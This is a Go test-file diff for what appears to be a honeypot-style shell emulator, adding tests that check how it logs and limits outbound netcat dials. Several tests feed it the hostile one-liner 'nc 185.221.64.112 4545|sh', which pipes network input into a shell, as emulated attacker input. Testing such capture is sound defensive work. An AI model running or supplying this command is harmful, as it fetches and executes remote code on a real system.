@@ -6,6 +6,8 @@ import (
 	"io"
 	"net"
 	"strings"
+	"sync"
+	"syscall"
 	"testing"
 	"time"
 
@@ -322,4 +324,112 @@ func TestCurlPipeCaptured(t *testing.T) {
 		}
 	}
 	t.Errorf("samples = %+v, want the page curl wrote to stdout", *samples)
+}
+
+type failingDialer struct {
+	mu     sync.Mutex
+	err    error
+	dialed []string
+}
+
+func (f *failingDialer) DialTCP(_ context.Context, address string) (net.Conn, error) {
+	f.mu.Lock()
+	f.dialed = append(f.dialed, address)
+	f.mu.Unlock()
+	return nil, f.err
+}
+
+func (*failingDialer) Limit() int64 { return 1 << 20 }
+
+// TestNetcatFailedDialNotRedialedAndRecordsXfer verifies that a failed outbound
+// nc dial is NOT redialed by harvestInputTCP in the same command, emits an
+// xfer telemetry event immediately after the cmd event, and can still be
+// retried in a later session.
+func TestNetcatFailedDialNotRedialedAndRecordsXfer(t *testing.T) {
+	st, err := store.Open(t.Context(), "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = st.Close() }) //nolint:errcheck // test cleanup
+	ub, err := ubuntuamd64.New(nil, ubuntuamd64.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	dialer := &failingDialer{err: syscall.ECONNREFUSED}
+	h := New(Config{Store: st, Env: ub, Net: dialer})
+
+	res := execNC(t, h, "nc 185.221.64.112 4545|sh")
+	h.WaitURLFetches()
+
+	dialer.mu.Lock()
+	firstDials := len(dialer.dialed)
+	dialer.mu.Unlock()
+	if firstDials != 1 {
+		t.Fatalf("dial count = %d, want 1 (harvestInputTCP must not redial failed nc target)", firstDials)
+	}
+	events, err := st.ListEvents(t.Context(), res.SID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	cmdIdx, xferIdx := -1, -1
+	for i, ev := range events {
+		if ev.Kind == "cmd" {
+			cmdIdx = i
+		}
+		if ev.Kind == "xfer" {
+			xferIdx = i
+		}
+	}
+	if cmdIdx < 0 || xferIdx != cmdIdx+1 {
+		t.Fatalf("events = %+v, want xfer immediately after cmd", events)
+	}
+	xfer := events[xferIdx]
+	if xfer.Input != "" || xfer.ExitCode != 0 {
+		t.Errorf("xfer event input=%q exit=%d, want empty input and exit 0", xfer.Input, xfer.ExitCode)
+	}
+	for _, want := range []string{"tool=nc", `target="185.221.64.112:4545"`, "rx=0 tx=0", `status="connection refused"`} {
+		if !strings.Contains(xfer.Output, want) {
+			t.Errorf("xfer.Output = %q, missing %q", xfer.Output, want)
+		}
+	}
+
+	// A later session should still attempt the target rather than caching the failure.
+	execNC(t, h, "nc 185.221.64.112 4545|sh")
+	h.WaitURLFetches()
+	dialer.mu.Lock()
+	totalDials := len(dialer.dialed)
+	dialer.mu.Unlock()
+	if totalDials != 2 {
+		t.Errorf("total dials across two sessions = %d, want 2", totalDials)
+	}
+}
+
+func TestNetcatSuccessRecordsXferBytes(t *testing.T) {
+	script := "echo hello-from-nc\n" + strings.Repeat("#", 40) + "\n"
+	srv := &fakeServer{serve: func(c net.Conn) { _, _ = c.Write([]byte(script)) }} //nolint:errcheck // test server
+	st, err := store.Open(t.Context(), "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = st.Close() }) //nolint:errcheck // test cleanup
+	ub, err := ubuntuamd64.New(nil, ubuntuamd64.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := New(Config{Store: st, Env: ub, Net: srv})
+	res := execNC(t, h, "nc 185.221.64.112 4545|sh")
+	events, err := st.ListEvents(t.Context(), res.SID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var gotXfer string
+	for _, ev := range events {
+		if ev.Kind == "xfer" {
+			gotXfer = ev.Output
+		}
+	}
+	if !strings.Contains(gotXfer, "tool=nc") || !strings.Contains(gotXfer, `target="185.221.64.112:4545"`) ||
+		!strings.Contains(gotXfer, "tx=0") || strings.Contains(gotXfer, "rx=0") {
+		t.Errorf("xfer event = %q, want non-zero rx and tx=0", gotXfer)
+	}
 }
